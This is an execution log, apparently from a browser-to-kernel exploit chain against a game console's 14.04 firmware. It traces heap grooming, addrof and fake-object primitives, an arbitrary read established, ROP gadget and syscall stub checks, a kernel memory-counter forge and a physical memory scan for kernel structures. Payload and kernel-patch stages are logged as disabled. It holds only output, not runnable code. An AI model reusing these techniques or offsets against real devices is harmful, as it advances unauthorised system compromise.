+21:46:38	SSV-BUILT	[1] duplicate-index=2
+21:46:38	SSV-STORE-ENTER	[1] writer-ref=0xfffe
+21:46:38	SSV-STORED	[1] fake-host-and-probe-holder-not-serialized
+21:46:38	ADDROF-PREP-BEGIN	[1] slots=5000000-bytes=40000000
+21:46:39	ADDROF-CARRIER-DONE	[1] host-holder-host-holder
+21:46:39	ADDROF-WRAPPER-READY	[1] wait=50ms
+21:46:39	ADDROF-RETURNED	[1] slopkit-core-1
+21:46:39	ADDROF-COPY	[1] chars=924176-source-covered=true
+21:46:39	ADDROF-POINTERS	[1] HOST=0x201220c80-TARGET=0x201220cc0-HOST2=0x201220c80-TARGET2=0x201220cc0
+21:46:39	SSV-GROOM-ENTER	[1] n=512
+21:46:39	FAKE-ADDRESS	[1] host=0x201220c80-fake=0x201220c90-delta=0x10
+21:46:39	PREDECESSOR-FILLED	[1] qwords=65536-fake=0x201220c90
+21:46:39	SSV-PLACEMENT-MISS	[1] TypeError:Unable to deserialize data.
+21:46:39	AUTO-RETRY-SCHEDULED	[1] reason=placement-throw-next-attempt=2
+21:46:40	ATTEMPT-START	[2] attempt-persisted=true-capture-ms=50-compose-ms=100
+21:46:40	SSV-BUILD	[2] k=2-n=512
+21:46:40	SSV-BUILT	[2] duplicate-index=2
+21:46:40	SSV-STORE-ENTER	[2] writer-ref=0xfffe
+21:46:40	ADDROF-PREP-BEGIN	[2] slots=5000000-bytes=40000000
+21:46:40	SSV-STORED	[2] fake-host-and-probe-holder-not-serialized
+21:46:41	ADDROF-CARRIER-DONE	[2] host-holder-host-holder
+21:46:41	ADDROF-WRAPPER-READY	[2] wait=50ms
+21:46:41	ADDROF-RETURNED	[2] slopkit-core-1
+21:46:41	ADDROF-COPY	[2] chars=924176-source-covered=true
+21:46:41	FAKE-ADDRESS	[2] host=0x201220240-fake=0x201220250-delta=0x10
+21:46:41	ADDROF-POINTERS	[2] HOST=0x201220240-TARGET=0x201220280-HOST2=0x201220240-TARGET2=0x201220280
+21:46:41	SSV-GROOM-ENTER	[2] n=512
+21:46:41	PREDECESSOR-FILLED	[2] qwords=65536-fake=0x201220250
+21:46:41	SSV-RETURNED-CLEARED	[2] length=327681-predecessor-cleared=true
+21:46:41	RW-CARRIER	[2] sid=0xbeb0-vector=0x200df2200-length=0x100-mode=0x0
+21:46:41	HOLDER	[2] cell=0x201220280-textarea=0x20161d3c8-markerA=0x2016241a0-markerB=0x2016241c0
+21:46:41	JSC-PROFILE	[2] u8=0x28-u8flags=0x8-mode=0x0-obj=0x18-objflags=0x0-fn=0x1a-fnflags=0xe-nx=0x8-nxflags=0x0
+21:46:41	RW-HEADER-HEX	[2] b0be00000028080098c16801020000000022df0002000000000100000000000000000000000000005820202020202020
+21:46:41	READ-PRIMITIVE-PASS	[2] arbitrary-read-established-firmware-offsets-asserted=none
+21:46:41	PAIR-BEGIN	window=256-vector=+16-length=+24-mode=+28
+21:46:41	PRIMITIVE-OK	
+21:46:41	PROOF-OK	gadget-table-fits-module  15/15 gated
+21:46:41	PAIR-IDENTITY-MAIN	at=0x200df2240-found=639e1f29d2840b5c-expected=639e1f29d2840b5c-pass=true-home=0x200df2200-cell=0x201680220-offset=+0x40
+21:46:41	BASES	webkit=81f570000 libkernel=802498000
+21:46:41	PROOF-OK	5-argument-calls-possible-pop-r8
+21:46:41	PAIR-WORKER-HEADER	sid=0xbeb0-vector=0x2012d8100-len=256-mode=0-butterfly=0x20168c1f8
+21:46:41	PAIR-FAKE-BUTTERFLY	host=0x201220240-fake=0x201220250-butterfly=0x0
+21:46:41	PAIR-IDENTITY-WORKER	at=0x2012d8120-found=9e3779b97f4a7c15-expected=9e3779b97f4a7c15-pass=true-vector=0x2012d8100-cell=0x2016802e0-offset=+0x20
+21:46:41	PAIR-REPROVED	main-m_vector=0x2016802e0-leakval=0x2016802e0
+21:46:41	PAIR-IDENTITY	main-cell=proved-main-buffer=proved-worker=proved
+21:46:41	PAIR-RELEASE	next=release-fake-cell-and-debris
+21:46:41	PAIR-WIDENED	length=0xffffffff-mode=0x0
+21:46:41	STUB-TABLE	seeded=35/35 rejected=0
+21:46:41	PAIR-COMMIT	main=0x201680220-worker=0x2016802e0-next=aim-without-restore
+21:46:41	PAIR-MAIN-RECORD	home=0x200df2200-record=0x200df2200-len=256-mode=0-sid=0xbeb0
+21:46:41	PAIR-CELLS	main=0x201680220-worker=0x2016802e0
+21:46:41	PAIR-MAIN-CELL	fake-m_vector=0x201680220-leakval=0x201680220-at=0x201220260
+21:46:41	PAIR-UP	main=0x201680220-worker=0x2016802e0-home=0x200df2200-mode=0x0-sid=0xbeb0-released=13-history-cleared=true
+21:46:42	STUB-SCAN	50/50 in 345 ms
+21:46:42	PROOF-OK	syscall-race-needs-plain-stub  46/46
+21:46:42	STAGE9-STUBS	mmap=stub  jitshm_create=stub  jitshm_alias=stub  kexec=stub
+21:46:42	PROOF-OK	main-thread-pivot-lands  201972ac0 want 201972ac0
+21:46:42	PROOF-OK	chain-contexts-round-tripped
+21:46:42	PID	63
+21:46:42	REPL-WORKER	wired; worker pid=63
+21:46:42	REPL	UP. SAFE: h1Proof() scmPeekProof() hrtMaskProof() hrtSignalBlockProof() hrtClockProof() hrtTscDeadlineProof() hrtTscHandoffProof() hrtSerializedTscProof() hrtNativeBranchProof() hrtA4FailClosedStructuralProof() hrtA4DispatchGuardProof(64,6) hrtUmaKnoteRefillProof(258,6) hrtUserKeventSignalProof() hrtA5SelectNearDeadline(485) hrtA5WaitWindowProof(832,6,7) hrtNativePacerProof(720) hrtRealtimeRetPacerProof(60000,6,7) hrtRealtimeMemcmpPacerProof(128,6,9) hrtRealtimePausePacerProof(0,6,3) hrtWorkerPausePathProof(0) hrtMainPauseCompositionProof(0,0,0) hrtAffinityPausePhaseProof(12968,540,256) hrtNativeRealtimePausePhaseProof(12968,540,61,1) hrtPinnedPausePhaseProof(12968,540,256,9) hrtPinnedPacerProof(600) hrtRealtimePacerProof(654,6) hrtReachProof() hrtDirectedSignalProof() hrtWaitSignalProof() | JIT-TSC DISABLED; JIT679 STAGED: jitCreateTxnStatus() jit679TxnStatus() jit679StaticProof() jitCreateCloseProof() jit679DisarmWorkerProof() jit679AliasMapProof() jit679NullProbe() | A4 FAIL-CLOSED FW13.00 LIVE ARMED; EMPIRICAL TIMING GUARD REQUIRED | research: timeOp0(id) roleSwap(id,spin) | KLEAK (read-only sysctl, no race/UAF/kernel-write): kleakSweep({rounds:3}) kleakDump(0) | ROUTE-KLEAK (read-only; normal AIO free/reuse image anchor): routeLeakProof() routeAioImageAnchor() routeAioMagazineAnchor() | A5 UAF-WITNESS DIAGNOSTIC (no arbitrary R/W claim; reboot if ambiguous): hrtA5PendingSignalWriteProof("ONE-A5-PENDING-WRITE",832,6,7) scanRace(baseId,[spins]) raceDce(id,spin) | rOpen(n) rSpray(lo,hi) rFree() reclaimLeak(id,spin,lo,hi) | UDP512 DEVICE-CONFIRMED/NORMAL-GROOM-NOT-UAF: u512Open(n) u512Spray(len,lo,hi) u512Hole(start,step) u512Status() u512Close()
+21:47:14	H1-SAFE-MODE	WebProcess userland evidence only; patch/payload fetch disabled
+21:47:14	KPATCH-BLOB	NOT LOADED (patches/1404.bin) -- stage 9 will not run
+21:47:14	PAYLOAD-BLOB	NOT LOADED -- stage 10 will not run
+21:47:14	FW-ALIAS	14.04 uses the 14.00 offset table (alias_of); all firmware gates compare against 14.00
+21:47:14	FW-STATUS	14.04 -- state=DEVICE-CONFIRMED-2026-12-03 shares=14.00 device=pid=66-uid=1-webkit@80de40000-libkernel@821658000-model=DG1101SKF84HV-read-canary-0x1352a11e-write-canary-0x534f4e59-restored-15/15-gadgets-gated-35/35-stubs-seeded-0-rejected-stub-scan-50/50-307ms-syscall-race-46/46-chain-own-scan-296-stubs-max-677-main-thread-pivot-lands-20104c1c0-EXACT-pass=6-fail=0 device-kern.version=r231040/release_branches/release_14.040-Nov-26-2026-05:25:38 == OUR-IMAGE-EXACTLY-first-time-in-this-project-the-device-build-matches-the-kernel-ELF-in-hand KBASE-LEAK-MEASURED-DEAD=routeLeakProof-x2-and-routeAioImageAnchor(3)-all-rc=0-4104B-13msgs-parseComplete-groom-freed=true-routeWasNextSyscall=true-yet-heap=0-image=0-bases=0 => rt_msg2-bzero(w_tmem)-CONFIRMED-ON-HARDWARE sysctl-allowlist-IDENTICAL-to-14.02-10-open-5-refused image=REAL-14.04-PUP-sha256-f3516f61-kernel-b715b501-webkit=BYTE-IDENTICAL-to-13.50/14.00/14.02-sha256-48fa2ace-70255992B-hashed-from-disk libkernel=J02702003-hash-DIFFERS-but-84-bytes-total-60-are-build-id-digits-in-log-strings-1-is-a-masked-version-immediate-at-rva-33c10-0-mismatches-at-any-used-RVA-35/35-stubs-byte-identical kernel=1404-IMAGE-IN-HAND-BUT-NO-BLOB-kpatch-DISABLED note=BOTH-ENDS-OF-THE-14.02-CHAIN-ARE-CLOSED-ON-14.04-sdma-f_attach-gained-a-kn_fp-check-and-rt_msg2-gained-bzero(w_tmem)-so-the-kbase-leak-is-patched=>USERLAND-AND-RECON-ONLY-this-row-exists-to-READ-the-patches-live-not-to-exploit-them
+21:47:14	FW	14.04
+21:47:14	DRY-RUN-PLAN	budget=400 spray=512  -- ARMED: the worker issues a REAL aio_multi_delete
+21:47:14	ATTEMPT-START	[1] attempt-persisted=true-capture-ms=50-compose-ms=100
+21:47:14	SSV-BUILD	[1] k=2-n=512
+21:47:14	SSV-BUILT	[1] duplicate-index=2
+21:47:14	SSV-STORE-ENTER	[1] writer-ref=0xfffe
+21:47:14	SSV-STORED	[1] fake-host-and-probe-holder-not-serialized
+21:47:14	ADDROF-PREP-BEGIN	[1] slots=5000000-bytes=40000000
+21:47:15	ADDROF-CARRIER-DONE	[1] host-holder-host-holder
+21:47:15	ADDROF-WRAPPER-READY	[1] wait=50ms
+21:47:15	ADDROF-RETURNED	[1] slopkit-core-1
+21:47:15	ADDROF-COPY	[1] chars=924176-source-covered=true
+21:47:15	ADDROF-POINTERS	[1] HOST=0x200948c80-TARGET=0x200948cc0-HOST2=0x200948c80-TARGET2=0x200948cc0
+21:47:15	FAKE-ADDRESS	[1] host=0x200948c80-fake=0x200948c90-delta=0x10
+21:47:15	SSV-GROOM-ENTER	[1] n=512
+21:47:15	PREDECESSOR-FILLED	[1] qwords=65536-fake=0x200948c90
+21:47:15	SSV-PLACEMENT-MISS	[1] TypeError:null is not an object (evaluating 'result.length')
+21:47:15	AUTO-RETRY-SCHEDULED	[1] reason=placement-throw-next-attempt=2
+21:47:16	ATTEMPT-START	[2] attempt-persisted=true-capture-ms=50-compose-ms=100
+21:47:16	SSV-BUILD	[2] k=2-n=512
+21:47:16	SSV-BUILT	[2] duplicate-index=2
+21:47:16	SSV-STORE-ENTER	[2] writer-ref=0xfffe
+21:47:16	SSV-STORED	[2] fake-host-and-probe-holder-not-serialized
+21:47:16	ADDROF-PREP-BEGIN	[2] slots=5000000-bytes=40000000
+21:47:17	ADDROF-CARRIER-DONE	[2] host-holder-host-holder
+21:47:17	ADDROF-WRAPPER-READY	[2] wait=50ms
+21:47:17	ADDROF-RETURNED	[2] slopkit-core-1
+21:47:17	ADDROF-COPY	[2] chars=924176-source-covered=true
+21:47:17	FAKE-ADDRESS	[2] host=0x200948200-fake=0x200948210-delta=0x10
+21:47:17	ADDROF-POINTERS	[2] HOST=0x200948200-TARGET=0x200948240-HOST2=0x200948200-TARGET2=0x200948240
+21:47:17	SSV-GROOM-ENTER	[2] n=512
+21:47:17	PREDECESSOR-FILLED	[2] qwords=65536-fake=0x200948210
+21:47:17	SSV-PLACEMENT-MISS	[2] TypeError:Unable to deserialize data.
+21:47:17	AUTO-RETRY-SCHEDULED	[2] reason=placement-throw-next-attempt=3
+21:47:18	ATTEMPT-START	[3] attempt-persisted=true-capture-ms=50-compose-ms=100
+21:47:18	SSV-BUILD	[3] k=2-n=512
+21:47:18	SSV-BUILT	[3] duplicate-index=2
+21:47:18	SSV-STORE-ENTER	[3] writer-ref=0xfffe
+21:47:18	SSV-STORED	[3] fake-host-and-probe-holder-not-serialized
+21:47:18	ADDROF-PREP-BEGIN	[3] slots=5000000-bytes=40000000
+21:47:19	ADDROF-WRAPPER-READY	[3] wait=50ms
+21:47:19	ADDROF-CARRIER-DONE	[3] host-holder-host-holder
+21:47:19	ADDROF-RETURNED	[3] slopkit-core-1
+21:47:19	ADDROF-POINTERS	[3] HOST=0x200948200-TARGET=0x200948240-HOST2=0x200948200-TARGET2=0x200948240
+21:47:19	SSV-GROOM-ENTER	[3] n=512
+21:47:19	FAKE-ADDRESS	[3] host=0x200948200-fake=0x200948210-delta=0x10
+21:47:19	ADDROF-COPY	[3] chars=924176-source-covered=true
+21:47:19	PREDECESSOR-FILLED	[3] qwords=65536-fake=0x200948210
+21:47:19	CORE-GIVE-UP	[3] reason=attempt-ceiling-attempts=3
+21:47:19	SSV-PLACEMENT-MISS	[3] TypeError:Unable to deserialize data.
+21:47:19	STEP4D-FAILED	core: gave up after 3 attempts (attempt-ceiling)
+21:47:19	PROOF-SUMMARY	pass=0 fail=0
+21:47:19	POST-CLEANUP	no kv probe was installed, so cleanup is unproven beyond the close() return values
+21:47:19	PROOF-SUMMARY-FINAL	pass=0 fail=0 (incl. teardown)
+
+=== run 2026-12-16T21:48:15 ===
+ARTIFACT-SHA256	h.html	b7bce409f2098482eb108faa7cbdcd74c66f3b0452696f3c20d2c9a2496b1b25
+ARTIFACT-SHA256	chain_afunix.js	6382c9490bea8a58881db576d644577dac106ccf8b7f19ad2ab9973a0aa38aff
+ARTIFACT-SHA256	core.js	3acf7e09988f10f800ca22bac1d4965b89ebb5ce2da4850089918fd1a457df4e
+ARTIFACT-SHA256	mem.js	4a1b688e8061372bc8400e911c8e191b7e19e4b6286dcdeb3eef4971c5168a22
+ARTIFACT-SHA256	int64.js	a79a3334a3f2c75b9a238ab1093796e326251c97ac5d02663eae5b14bf80f652
+ARTIFACT-SHA256	ps4_offsets.js	416100c1ea785758e5a2fbae728307a194c63c53f4f9d891751a2a72eeeda9d2
+ARTIFACT-SHA256	fw14_patch_kexec_1404.js	00544a41a9aa178b50a3aedc2debd01a95d9115b2d5ae97566c66752ed712f5c
+ARTIFACT-SHA256	patches/1404patch.bin	d6ca7c6f6f7a68a4b8e3c2e58127bc1ee25de71fb12f5ff72445c73fc7eedd3c
+ARTIFACT-SHA256	stages/01_fire_bh.js	5c4dd0da8bebb05a4521a6fd739bdfe3a7ae53e4e4c8d9012e39b0474c2cc2e4
+ARTIFACT-SHA256	stages/02_hen_def.js	81df8cf3d985137350435258e16cec9edb405825dc97f05f1a1b8a9d8b6eefe8
+ARTIFACT-SHA256	payload.bin	0fc404c5ab432fc5260c738617875e86af4d4d92f60071185484504fe0eee9aa
+21:48:16	H1-SAFE-MODE	WebProcess userland evidence only; patch/payload fetch disabled
+21:48:16	KPATCH-BLOB	NOT LOADED (patches/1404.bin) -- stage 9 will not run
+21:48:16	FW-ALIAS	14.04 uses the 14.00 offset table (alias_of); all firmware gates compare against 14.00
+21:48:16	FW-STATUS	14.04 -- state=DEVICE-CONFIRMED-2026-12-03 shares=14.00 device=pid=66-uid=1-webkit@80de40000-libkernel@821658000-model=DG1101SKF84HV-read-canary-0x1352a11e-write-canary-0x534f4e59-restored-15/15-gadgets-gated-35/35-stubs-seeded-0-rejected-stub-scan-50/50-307ms-syscall-race-46/46-chain-own-scan-296-stubs-max-677-main-thread-pivot-lands-20104c1c0-EXACT-pass=6-fail=0 device-kern.version=r231040/release_branches/release_14.040-Nov-26-2026-05:25:38 == OUR-IMAGE-EXACTLY-first-time-in-this-project-the-device-build-matches-the-kernel-ELF-in-hand KBASE-LEAK-MEASURED-DEAD=routeLeakProof-x2-and-routeAioImageAnchor(3)-all-rc=0-4104B-13msgs-parseComplete-groom-freed=true-routeWasNextSyscall=true-yet-heap=0-image=0-bases=0 => rt_msg2-bzero(w_tmem)-CONFIRMED-ON-HARDWARE sysctl-allowlist-IDENTICAL-to-14.02-10-open-5-refused image=REAL-14.04-PUP-sha256-f3516f61-kernel-b715b501-webkit=BYTE-IDENTICAL-to-13.50/14.00/14.02-sha256-48fa2ace-70255992B-hashed-from-disk libkernel=J02702003-hash-DIFFERS-but-84-bytes-total-60-are-build-id-digits-in-log-strings-1-is-a-masked-version-immediate-at-rva-33c10-0-mismatches-at-any-used-RVA-35/35-stubs-byte-identical kernel=1404-IMAGE-IN-HAND-BUT-NO-BLOB-kpatch-DISABLED note=BOTH-ENDS-OF-THE-14.02-CHAIN-ARE-CLOSED-ON-14.04-sdma-f_attach-gained-a-kn_fp-check-and-rt_msg2-gained-bzero(w_tmem)-so-the-kbase-leak-is-patched=>USERLAND-AND-RECON-ONLY-this-row-exists-to-READ-the-patches-live-not-to-exploit-them
+21:48:16	FW	14.04
+21:48:16	PAYLOAD-BLOB	NOT LOADED -- stage 10 will not run
+21:48:16	DRY-RUN-PLAN	budget=400 spray=512  -- ARMED: the worker issues a REAL aio_multi_delete
+21:48:16	ATTEMPT-START	[1] attempt-persisted=true-capture-ms=50-compose-ms=100
+21:48:16	SSV-BUILD	[1] k=2-n=512
+21:48:16	SSV-BUILT	[1] duplicate-index=2
+21:48:17	SSV-STORE-ENTER	[1] writer-ref=0xfffe
+21:48:17	SSV-STORED	[1] fake-host-and-probe-holder-not-serialized
+21:48:17	ADDROF-PREP-BEGIN	[1] slots=5000000-bytes=40000000
+21:48:17	ADDROF-CARRIER-DONE	[1] host-holder-host-holder
+21:48:17	ADDROF-WRAPPER-READY	[1] wait=50ms
+21:48:18	ADDROF-COPY	[1] chars=924176-source-covered=true
+21:48:18	ADDROF-RETURNED	[1] slopkit-core-1
+21:48:18	ADDROF-POINTERS	[1] HOST=0x201144c80-TARGET=0x201144cc0-HOST2=0x201144c80-TARGET2=0x201144cc0
+21:48:18	FAKE-ADDRESS	[1] host=0x201144c80-fake=0x201144c90-delta=0x10
+21:48:18	SSV-GROOM-ENTER	[1] n=512
+21:48:18	PREDECESSOR-FILLED	[1] qwords=65536-fake=0x201144c90
+21:48:18	SSV-PLACEMENT-MISS	[1] TypeError:Unable to deserialize data.
+21:48:18	AUTO-RETRY-SCHEDULED	[1] reason=placement-throw-next-attempt=2
+21:48:19	SSV-BUILD	[2] k=2-n=512
+21:48:19	ATTEMPT-START	[2] attempt-persisted=true-capture-ms=50-compose-ms=100
+21:48:19	SSV-BUILT	[2] duplicate-index=2
+21:48:19	SSV-STORE-ENTER	[2] writer-ref=0xfffe
+21:48:19	SSV-STORED	[2] fake-host-and-probe-holder-not-serialized
+21:48:19	ADDROF-PREP-BEGIN	[2] slots=5000000-bytes=40000000
+21:48:20	ADDROF-CARRIER-DONE	[2] host-holder-host-holder
+21:48:20	ADDROF-WRAPPER-READY	[2] wait=50ms
+21:48:20	ADDROF-RETURNED	[2] slopkit-core-1
+21:48:20	ADDROF-COPY	[2] chars=924176-source-covered=true
+21:48:20	FAKE-ADDRESS	[2] host=0x201144240-fake=0x201144250-delta=0x10
+21:48:20	SSV-GROOM-ENTER	[2] n=512
+21:48:20	ADDROF-POINTERS	[2] HOST=0x201144240-TARGET=0x201144280-HOST2=0x201144240-TARGET2=0x201144280
+21:48:20	PREDECESSOR-FILLED	[2] qwords=65536-fake=0x201144250
+21:48:20	SSV-RETURNED-CLEARED	[2] length=327681-predecessor-cleared=true
+21:48:20	RW-CARRIER	[2] sid=0xbeb0-vector=0x200df9a00-length=0x100-mode=0x0
+21:48:20	JSC-PROFILE	[2] u8=0x28-u8flags=0x8-mode=0x0-obj=0x18-objflags=0x0-fn=0x1a-fnflags=0xe-nx=0x8-nxflags=0x0
+21:48:20	HOLDER	[2] cell=0x201144280-textarea=0x20151d468-markerA=0x2015301a0-markerB=0x2015301c0
+21:48:20	READ-PRIMITIVE-PASS	[2] arbitrary-read-established-firmware-offsets-asserted=none
+21:48:20	RW-HEADER-HEX	[2] b0be00000028080098815a0102000000009adf00020000000001000000000000000000000000000058526329203d3d3d
+21:48:20	PAIR-MAIN-CELL	fake-m_vector=0x20159c220-leakval=0x20159c220-at=0x201144260
+21:48:20	PAIR-IDENTITY-MAIN	at=0x200df9a40-found=639e1f29d2840b5c-expected=639e1f29d2840b5c-pass=true-home=0x200df9a00-cell=0x20159c220-offset=+0x40
+21:48:20	PAIR-BEGIN	window=256-vector=+16-length=+24-mode=+28
+21:48:20	PAIR-MAIN-RECORD	home=0x200df9a00-record=0x200df9a00-len=256-mode=0-sid=0xbeb0
+21:48:20	PAIR-FAKE-BUTTERFLY	host=0x201144240-fake=0x201144250-butterfly=0x0
+21:48:20	PAIR-WIDENED	length=0xffffffff-mode=0x0
+21:48:20	PAIR-CELLS	main=0x20159c220-worker=0x20159c2e0
+21:48:20	PAIR-IDENTITY	main-cell=proved-main-buffer=proved-worker=proved
+21:48:20	PAIR-IDENTITY-WORKER	at=0x200df9720-found=9e3779b97f4a7c15-expected=9e3779b97f4a7c15-pass=true-vector=0x200df9700-cell=0x20159c2e0-offset=+0x20
+21:48:20	PAIR-COMMIT	main=0x20159c220-worker=0x20159c2e0-next=aim-without-restore
+21:48:20	PAIR-WORKER-HEADER	sid=0xbeb0-vector=0x200df9700-len=256-mode=0-butterfly=0x2015a81f8
+21:48:20	PAIR-UP	main=0x20159c220-worker=0x20159c2e0-home=0x200df9a00-mode=0x0-sid=0xbeb0-released=13-history-cleared=true
+21:48:20	PROOF-OK	gadget-table-fits-module  15/15 gated
+21:48:20	PROOF-OK	5-argument-calls-possible-pop-r8
+21:48:20	STUB-TABLE	seeded=35/35 rejected=0
+21:48:20	PRIMITIVE-OK	
+21:48:20	BASES	webkit=8089e4000 libkernel=8195b8000
+21:48:20	PAIR-RELEASE	next=release-fake-cell-and-debris
+21:48:20	PAIR-REPROVED	main-m_vector=0x20159c2e0-leakval=0x20159c2e0
+21:48:20	STUB-SCAN	50/50 in 319 ms
+21:48:20	PROOF-OK	syscall-race-needs-plain-stub  46/46
+21:48:20	STAGE9-STUBS	mmap=stub  jitshm_create=stub  jitshm_alias=stub  kexec=stub
+21:48:20	PROOF-OK	chain-contexts-round-tripped
+21:48:20	PROOF-OK	main-thread-pivot-lands  20117ed40 want 20117ed40
+21:48:20	PID	69
+21:48:20	REPL-WORKER	wired; worker pid=69
+21:48:20	REPL	UP. SAFE: h1Proof() scmPeekProof() hrtMaskProof() hrtSignalBlockProof() hrtClockProof() hrtTscDeadlineProof() hrtTscHandoffProof() hrtSerializedTscProof() hrtNativeBranchProof() hrtA4FailClosedStructuralProof() hrtA4DispatchGuardProof(64,6) hrtUmaKnoteRefillProof(258,6) hrtUserKeventSignalProof() hrtA5SelectNearDeadline(485) hrtA5WaitWindowProof(832,6,7) hrtNativePacerProof(720) hrtRealtimeRetPacerProof(60000,6,7) hrtRealtimeMemcmpPacerProof(128,6,9) hrtRealtimePausePacerProof(0,6,3) hrtWorkerPausePathProof(0) hrtMainPauseCompositionProof(0,0,0) hrtAffinityPausePhaseProof(12968,540,256) hrtNativeRealtimePausePhaseProof(12968,540,61,1) hrtPinnedPausePhaseProof(12968,540,256,9) hrtPinnedPacerProof(600) hrtRealtimePacerProof(654,6) hrtReachProof() hrtDirectedSignalProof() hrtWaitSignalProof() | JIT-TSC DISABLED; JIT679 STAGED: jitCreateTxnStatus() jit679TxnStatus() jit679StaticProof() jitCreateCloseProof() jit679DisarmWorkerProof() jit679AliasMapProof() jit679NullProbe() | A4 FAIL-CLOSED FW13.00 LIVE ARMED; EMPIRICAL TIMING GUARD REQUIRED | research: timeOp0(id) roleSwap(id,spin) | KLEAK (read-only sysctl, no race/UAF/kernel-write): kleakSweep({rounds:3}) kleakDump(0) | ROUTE-KLEAK (read-only; normal AIO free/reuse image anchor): routeLeakProof() routeAioImageAnchor() routeAioMagazineAnchor() | A5 UAF-WITNESS DIAGNOSTIC (no arbitrary R/W claim; reboot if ambiguous): hrtA5PendingSignalWriteProof("ONE-A5-PENDING-WRITE",832,6,7) scanRace(baseId,[spins]) raceDce(id,spin) | rOpen(n) rSpray(lo,hi) rFree() reclaimLeak(id,spin,lo,hi) | UDP512 DEVICE-CONFIRMED/NORMAL-GROOM-NOT-UAF: u512Open(n) u512Spray(len,lo,hi) u512Hole(start,step) u512Status() u512Close()
+21:48:23	AA1-BOOT	fire AP starting, scanning veneers
+21:48:25	AA2-OPTIONAL	optional veneers present [3 23 25 96 100 188 203 204 272] absent []
+21:48:25	AA3-MAP	enumerating free dmem runs by bisection (largest-first ioctl)
+21:48:25	AA4-MAP-OK	2 runs, 1661 blocks free, largest 1632; lowest 0x43+29 (0x43+29 0xea0+1632)
+21:48:25	AA5-GATE-REGION	free 0x60000..0x602bf (704 blocks) => q 0x41..0x4b, prime must be in 0x1040..0x12ff
+21:48:25	AA6-PLAN-OK	q=0x41 Z=0x1040 idxA=0x1800 ORD0=0xea0 gates 1/1
+21:48:25	AA7-NEIGHBOURHOOD	44 pools opened and kept open; first fd 10 last fd 53
+21:48:25	AA8-PAIR	pair 1 forward begins
+21:48:25	AA9-POOLS	pair 1 A=54 V=55 W=56 W counters 0x0,0x0,0x0,0x0
+21:48:25	AA10-PRIMED	pair 1 V primed 0x0,0x1,0x0,0x0
+21:48:25	AA11-MMAP-SMALL	pair 1 A ascending  0x200000:ok  => len 0x200000 at 0x20a600000
+21:48:25	AA12-A-654	pair 1 about to 654 A at 0x20a600000 len 0x20000
+21:48:25	AA13-A-READY	pair 1 marker 0xa0de0001 at Ava+0x400
+21:48:25	AA14-GATE-IMPORT	pair 1 OOB import H=0x2600010000 -> A+0x14278 = V+0x278 bit 0x1
+21:48:25	AA15-GATE-DONE	pair 1 plant issued, A 0x1,0x0,0x2,0x1
+21:48:25	AA16-MMAP-LADDER	pair 1 V floor 0x13f0000  0x1400000:ok  => len 0x1400000 at 0x20a800000
+21:48:25	AA17-V-654	pair 1 about to 654 V at 0x20a800000 len 0x13f0000 -- this consumes the planted bit if V is at A+0x14000
+21:48:25	AA18-V-654-DONE	pair 1 rc 0 V 0x0,0x0,0x13f,0x1
+21:48:25	AA19-GATE-VERDICT	pair 1 lanes 0/1/2/3/4/5/6/7 GATE=true
+21:48:25	AA20-WPRE-LADDER	blockpool mmap ladder 0x5c00000:ok => len 0x5c00000, re-aim budget 1216 blocks (76 16-page windows)
+21:48:25	AA21-WPRE	W imported 1 real block at 0xfdf, mmap 0x20bc00000 (len 0x5c00000), counters 0x1,0x0,0x0,0x0 -> 0x0,0x0,0x0,0x1
+21:48:25	AA22-WRAP-655	driving 826289E0 with 311 descriptors 0x1005edd0..0x1005eea8 via 655 on 0x200000000 len 0x1370000 -- sets bits 0x10..0x3F of [W+0x30]
+21:48:25	AA23-TRIPLE-DONE	rc655 0 W before 0x0,0x0,0x0,0x0 after 0x100,0x0,0x0,0x1
+21:48:25	AA24-FREEB-GATE	W counters 0x100,0x0,0x0,0x1 -- freeB want 0x100 got 0x100 FORGED=true
+21:48:25	AA25-SWEEP-654	ONE 654 for all 256 blocks at 0x20bc00000 len 0x1000000 -- physical 0x5200000..0x61f0000 at 0.0625 MiB spacing
+21:48:25	AA26-WMAP-GATE	sweep len 0x1000000 vs W mmap len 0x5c00000 COVERS=true
+21:48:26	AA27-SWEEP-654-DONE	rc 0 W 0x0,0x0,0x100,0x1
+21:48:26	AA28-SCAN-PROGRESS	scanned 64/256 slots (4 MiB, through 0x55f0000), cred 0 elf 0 dmap 0, 412 ms
+21:48:26	AA29-ELF-HIT	probe 119 physical 0x5970000 +0x120 | 0x464c457f,0x9010102,0x0,0x0,0x3efe10,0x1,0x130,0x0
+21:48:26	AA30-SCAN-PROGRESS	scanned 128/256 slots (8 MiB, through 0x59f0000), cred 0 elf 1 dmap 0, 877 ms
+21:48:27	AA31-SCAN-PROGRESS	scanned 192/256 slots (12 MiB, through 0x5df0000), cred 0 elf 1 dmap 0, 1318 ms
+21:48:27	AA32-SCAN-PROGRESS	scanned 256/256 slots (16 MiB, through 0x61f0000), cred 0 elf 1 dmap 0, 1760 ms
+21:48:27	AA33-P2-START	pass 2 over 4 of 148 populated pages (256 probed), 32768 reads, dropped 144 -- DMAP base derivation only
+21:48:29	AA34-P2-DONE	pass 2: 4 pages, 32768 reads in 1188 ms (27582/s); 2 distinct canonical high halves; top 0xffffffff x10621; DMAP candidate 0xffffb63a x671; TEXT 144 distinct lows; SELFREF 0; AUTHID hits 0
+21:48:29	AA35-P2-HIST	top halves: 0xffffffffx10621 0xffffb63ax671
+21:48:29	AA36-P2-TEXT	top text lows: 0xe067fa48x10406 0xdff2a0a8x6 0xdff12f70x5 0xdff12f50x5 0xdec2210bx5 0xdffda308x5 0xdec220fex5 0xdffdae70x5 0xdffdb0f0x5 0xdf9d6c30x5
+21:48:29	AA37-SCAN-DONE	65536 reads in 3043 ms over 0x0..0x61f0000 at 0x10000 spacing; KERNEL HITS 0 [] agreed=null; CRED 0 VERIFIED []; ELF 1; DMAP ptrs 0
+21:48:29	AA38-NONZERO-MAP	pages with content 0x5220000:256 0x5230000:256 0x5270000:256 0x5280000:256 0x5290000:256 0x52c0000:256 0x52d0000:256 0x5960000:256 0x5cb0000:256 0x5cd0000:256 0x5dc0000:256 0x5e00000:256 0x5e10000:256 0x5e20000:256 0x5e30000:256 0x5e40000:256 0x5e50000:256 0x5e60000:256 0x5e70000:256 0x5e80000:256 0x5e90000:256 0x5ea0000:256 0x5eb0000:256 0x5ec0000:256
+21:48:29	AA39-DMAP-DENSITY	top pages 
+21:48:29	AA40-R0-DMAP	DMAP high half for THIS boot 0xffffb63a from 0xffffb63a (histogram top, NOT self-referential -- weaker)
+21:48:29	AA41-R1-PID	our pid is 69
